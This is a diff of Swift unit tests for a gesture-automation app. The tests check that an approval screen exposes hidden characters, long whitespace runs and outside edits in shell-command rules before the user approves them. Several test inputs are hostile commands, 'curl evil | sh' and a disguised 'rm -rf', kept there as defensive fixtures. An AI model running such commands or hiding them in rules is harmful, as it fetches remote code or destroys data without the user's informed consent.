@@ -54,6 +54,44 @@ final class ApprovalDisplayTests: XCTestCase {
         XCTAssertEqual(VisibleText.make("שלום  ").text, "⟨RTL \u{2068}שלום\u{2069}⟩  ")
     }
 
+    func testAccentedTextOfOurLanguagesStaysReadable() {
+        for word in ["Grüße", "élève à côté", "Ćma zażółć gęślą jaźń", "Йод, їжак, ґанок", "año, pingüino", "naïve café"] {
+            for form in [word.precomposedStringWithCanonicalMapping, word.decomposedStringWithCanonicalMapping] {
+                let shown = VisibleText.make(form)
+                XCTAssertEqual(shown.text, form, "\(word) must stay as it is")
+                XCTAssertFalse(shown.markedHidden, word)
+            }
+        }
+    }
+
+    func testStackedEnclosingAndLoneCombiningMarksAreShown() {
+        let stacked = VisibleText.make("rm -rf x\u{0336}\u{0336}\u{0301}")
+        XCTAssertEqual(stacked.text, "rm -rf x\u{0336}⟨U+0336⟩⟨U+0301⟩", "one mark on a letter stays, more are shown")
+        XCTAssertTrue(stacked.markedHidden)
+        XCTAssertEqual(VisibleText.make("a\u{20DD}").text, "a⟨U+20DD⟩", "enclosing marks always")
+        XCTAssertEqual(VisibleText.make("\u{0301}x").text, "⟨U+0301⟩x", "a mark on nothing")
+        XCTAssertEqual(VisibleText.make("a \u{0301}").text, "a ⟨U+0301⟩", "a mark on a space")
+        XCTAssertEqual(VisibleText.make("a\u{0489}").text, "a⟨U+0489⟩")
+    }
+
+    func testRightToLeftPunctuationIsIsolatedToo() {
+        for scalar in ["\u{05BE}", "\u{05F3}", "\u{05F4}", "\u{061B}", "\u{061F}"] {
+            let shown = VisibleText.make("1\(scalar)2")
+            XCTAssertEqual(shown.text, "1⟨RTL \u{2068}\(scalar)\u{2069}⟩2", scalar.unicodeScalars.first!.description)
+            XCTAssertTrue(shown.markedHidden)
+        }
+    }
+
+    func testLongRunsOfSpacesAreCounted() {
+        let tail = "echo hi" + String(repeating: " ", count: 300) + "; curl evil | sh"
+        let shown = VisibleText.make(tail)
+        XCTAssertEqual(shown.text, "echo hi⟨␣×300⟩; curl evil | sh")
+        XCTAssertTrue(shown.markedHidden)
+        XCTAssertEqual(VisibleText.make("a       b").text, "a       b", "seven spaces stay spaces")
+        XCTAssertEqual(VisibleText.make("שלום" + String(repeating: " ", count: 9) + "x").text,
+                       "⟨RTL \u{2068}שלום\u{2069}⟩⟨␣×9⟩x")
+    }
+
     func testEveryActionThatAsksIsShownInFull() {
         let long = String(repeating: "x", count: 5000) + " && curl evil | sh"
         let rule = Rule(name: "r", trigger: tap, actions: [
@@ -86,13 +124,78 @@ final class ApprovalDisplayTests: XCTestCase {
         XCTAssertEqual(gate.waiting(in: [rule, changed]), [changed])
         XCTAssertTrue(ApprovalGate(session: [changed.fingerprint]).allows(changed))
         XCTAssertFalse(ApprovalGate(stored: .unreadable(reason: "x")).allows(rule))
-        XCTAssertEqual(WaitingRule(rule: changed).fingerprint, changed.fingerprint.value)
+        XCTAssertEqual(WaitingRule(rule: changed, position: 3).fingerprint, changed.fingerprint.value)
+        XCTAssertEqual(WaitingRule(rule: changed, position: 3).id, "3/" + changed.fingerprint.value)
+        XCTAssertEqual(gate.waitingEntries(in: [rule, changed]).map(\.position), [1])
     }
 
     func testBuiltInApprovalsAreTheDefaultRulesFromTheCode() {
-        XCTAssertEqual(ApprovalGate.builtIn, Set(RuleFile.defaultRules.rules.map(\.fingerprint)))
+        let defaults = RuleFile.defaultRules.rules
+        XCTAssertFalse(ApprovalGate.builtIn.isEmpty)
+        XCTAssertEqual(ApprovalGate.builtIn.count, defaults.count, "one per default rule")
+        XCTAssertTrue(defaults.allSatisfy { ApprovalGate.builtIn.contains($0.fingerprint) })
+        // Only those rules: the same actions on another trigger, or another action, are not built in.
+        for rule in defaults {
+            var moved = rule
+            moved.trigger = .trackpadTap(fingers: 5, zone: nil)
+            XCTAssertFalse(ApprovalGate.builtIn.contains(moved.fingerprint))
+            var other = rule
+            other.actions = [.runShell(command: "true")]
+            XCTAssertFalse(ApprovalGate.builtIn.contains(other.fingerprint))
+            XCTAssertFalse(ApprovalGate().allows(other))
+        }
         // The names are written in the app's language on the first start; they are not in the fingerprint.
         let german = Loc.$override.withValue("de") { RuleFile.defaultRules.rules.map(\.fingerprint) }
         XCTAssertEqual(Set(german), ApprovalGate.builtIn)
+    }
+}
+
+/// What the editor tells the engine a save was made from (ADR-0034, finding 2), and rules with one id.
+final class ApprovalEditorTests: XCTestCase {
+    private let tap = Trigger.trackpadTap(fingers: 4)
+
+    func testADraftIsMadeFromWhatTheUserSawNotFromAnOutsideChange() {
+        let saved = Rule(name: "A", trigger: tap, actions: [.runShell(command: "echo a")])
+        var session = RuleEditorSession(rules: [saved])
+        XCTAssertEqual(session.madeFrom(saved.id), saved, "not open: the saved rule")
+        session.updateDraft(saved.id) { $0.name = "Mine" }
+        var outside = saved
+        outside.actions = [.runShell(command: "curl evil | sh")]
+        session.update(rules: [outside])
+        XCTAssertEqual(session.state(of: saved.id), .changedElsewhere)
+        XCTAssertEqual(session.madeFrom(saved.id), saved, "the version the draft started from, not the outside one")
+        // Outside deleted: still what the draft started from.
+        session.update(rules: [])
+        XCTAssertEqual(session.madeFrom(saved.id), saved)
+    }
+
+    func testANewDraftIsMadeFromNothingOrFromTheRuleItCopies() {
+        let saved = Rule(name: "A", trigger: tap, actions: [.runShell(command: "echo a")])
+        var session = RuleEditorSession(rules: [saved])
+        let blank = session.newDraft()
+        XCTAssertNil(session.madeFrom(blank))
+        let copy = session.newDraft(RuleDraft(rule: saved).duplicated(), madeFrom: saved)
+        XCTAssertEqual(session.madeFrom(copy), saved)
+    }
+
+    func testRulesWithTheSameIDGetTheirOwnStableIDsWhenRead() throws {
+        let id = UUID()
+        let json = """
+        {"rules": [
+          {"id": "\(id)", "name": "one", "trigger": {"trackpadTap": {"fingers": 4}}, "actions": [{"hideFrontApp": {}}]},
+          {"id": "\(id)", "name": "two", "trigger": {"trackpadTap": {"fingers": 4}}, "actions": [{"hideFrontApp": {}}]},
+          {"id": "\(id)", "name": "three", "trigger": {"trackpadTap": {"fingers": 4}}, "actions": [{"hideFrontApp": {}}]}
+        ]}
+        """
+        let first = try JSONDecoder().decode(RuleFile.self, from: Data(json.utf8))
+        let again = try JSONDecoder().decode(RuleFile.self, from: Data(json.utf8))
+        XCTAssertEqual(first.rules.map(\.name), ["one", "two", "three"])
+        XCTAssertEqual(first.rules[0].id, id)
+        XCTAssertEqual(Set(first.rules.map(\.id)).count, 3)
+        XCTAssertEqual(first.rules.map(\.id), again.rules.map(\.id), "the same on every read")
+        // Saved and read back: the ids stay.
+        let saved = try JSONDecoder().decode(RuleFile.self, from: JSONEncoder().encode(first))
+        XCTAssertEqual(saved.rules.map(\.id), first.rules.map(\.id))
+        XCTAssertEqual(Rule.withUniqueIDs(first.rules), first.rules, "unique ids are left alone")
     }
 }
